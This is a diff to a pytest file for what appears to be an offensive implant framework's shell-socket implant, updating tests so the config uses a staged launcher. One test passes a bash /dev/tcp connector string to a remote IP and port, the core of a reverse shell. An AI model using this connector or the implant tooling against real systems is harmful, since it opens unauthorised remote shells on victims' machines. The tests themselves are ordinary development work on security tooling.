@@ -34,7 +34,10 @@ class TestShellSocketImplantConfig:
 
         fs = contract.ImplantFilesystem.from_root(tmp_path)
         options = shell_socket.ShellSocketImplant.extract_options({})
-        cfg = shell_socket.ShellSocketImplant.build_config("127.0.0.1", 9000, options, filesystem=fs)
+        cfg = dataclasses.replace(
+            shell_socket.ShellSocketImplant.build_config("127.0.0.1", 9000, options, filesystem=fs),
+            launcher_kind=config.LauncherKind.STAGED,
+        )
 
         assert cfg.filesystem == fs
         shell_socket.ShellSocketImplant.validate(cfg)
@@ -44,7 +47,10 @@ class TestShellSocketImplantConfig:
 
         fs = contract.ImplantFilesystem.from_root(tmp_path)
         options = shell_socket.ShellSocketImplant.extract_options({})
-        cfg = shell_socket.ShellSocketImplant.build_config("127.0.0.1", 9000, options, filesystem=fs)
+        cfg = dataclasses.replace(
+            shell_socket.ShellSocketImplant.build_config("127.0.0.1", 9000, options, filesystem=fs),
+            launcher_kind=config.LauncherKind.STAGED,
+        )
 
         with pytest.raises(config.ParserError, match="Client launcher file does not exist"):
             shell_socket.ShellSocketImplant.validate(cfg)
@@ -58,7 +64,10 @@ class TestShellSocketImplantConfig:
 
         fs = contract.ImplantFilesystem.from_root(tmp_path)
         options = shell_socket.ShellSocketImplant.extract_options({})
-        cfg = shell_socket.ShellSocketImplant.build_config("127.0.0.1", 9000, options, filesystem=fs)
+        cfg = dataclasses.replace(
+            shell_socket.ShellSocketImplant.build_config("127.0.0.1", 9000, options, filesystem=fs),
+            launcher_kind=config.LauncherKind.STAGED,
+        )
 
         with pytest.raises(config.ParserError, match="Stager launcher file does not exist"):
             shell_socket.ShellSocketImplant.validate(cfg)
@@ -67,11 +76,14 @@ class TestShellSocketImplantConfig:
 class TestShellSocketImplantRuntime:
     """Verify ShellSocketImplant runtime creation and asset delivery."""
 
-    def test_build_runtime__renders_bundled_staged_launcher_by_default(self) -> None:
-        """Verify default bundled stager renders with substituted transport connector."""
+    def test_build_runtime__renders_bundled_staged_launcher(self) -> None:
+        """Verify bundled stager renders when launcher_kind is STAGED."""
 
         options = shell_socket.ShellSocketImplant.extract_options({})
-        cfg = shell_socket.ShellSocketImplant.build_config("192.168.1.50", 5555, options)
+        cfg = dataclasses.replace(
+            shell_socket.ShellSocketImplant.build_config("192.168.1.50", 5555, options),
+            launcher_kind=config.LauncherKind.STAGED,
+        )
         runtime = shell_socket.ShellSocketImplant.build_runtime(
             cfg,
             client_connector='exec 3<>"/dev/tcp/192.168.1.50/5555" || exit 1',
